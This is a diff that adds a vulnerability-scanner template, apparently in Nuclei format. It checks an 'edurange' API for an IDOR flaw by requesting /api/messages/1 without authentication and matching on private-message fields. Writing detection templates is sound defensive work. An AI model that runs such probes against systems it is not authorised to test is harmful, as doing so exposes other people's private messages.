@@ -1,0 +1,16 @@
+id: edurange-idor-private-messages
+info:
+  name: BOLA/IDOR - unauthenticated access to private messages
+  author: noospire
+  severity: high
+  tags: idor,bola,access-control
+http:
+  - method: GET
+    path: ["{{BaseURL}}/api/messages/1"]
+    matchers-condition: and
+    matchers:
+      - type: status
+        status: [200]
+      - type: word
+        words: ["sender_id", "recipient_id", "body"]
+        condition: and
